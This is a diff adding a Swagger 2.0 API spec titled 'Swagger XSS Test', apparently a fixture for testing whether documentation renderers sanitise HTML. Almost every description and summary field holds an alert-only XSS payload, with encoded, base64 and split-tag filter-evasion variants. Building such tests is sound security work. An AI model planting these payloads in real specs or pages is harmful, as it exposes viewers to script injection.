@@ -1,0 +1,33 @@
+{
+  "swagger": "2.0",
+  "info": {
+    "title": "Swagger XSS Test",
+    "version": "1.0.0",
+    "description": "<div style='width:100px;height:100px;background:red' onpointerenter=alert('PointerEnter XSS')>Hover me</div>"
+  },
+  "paths": {
+    "/xss": {
+      "get": {
+        "summary": "<svg/onload=&#97;&#108;&#101;&#114;&#116;&#40;&#39;SVG Unicode&#39;&#41;>",
+        "description": "<img src='data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoJ0Jhc2U2NCcpcz4='>",
+        "operationId": "xssTest",
+        "responses": {
+          "200": {
+            "description": "<script>eval`alert('Eval XSS')`</script>"
+          }
+        }
+      }
+    },
+    "/html-injection": {
+      "get": {
+        "summary": "<a href='javascript:alert(`LinkXSS`)'>ClickMe</a>",
+        "description": "&lt;img src=x onerror=alert(`EntityXSS`)&gt;",
+        "responses": {
+          "200": {
+            "description": "<scr<script>ipt>alert('BrokenTag XSS')</script>"
+          }
+        }
+      }
+    }
+  }
+}
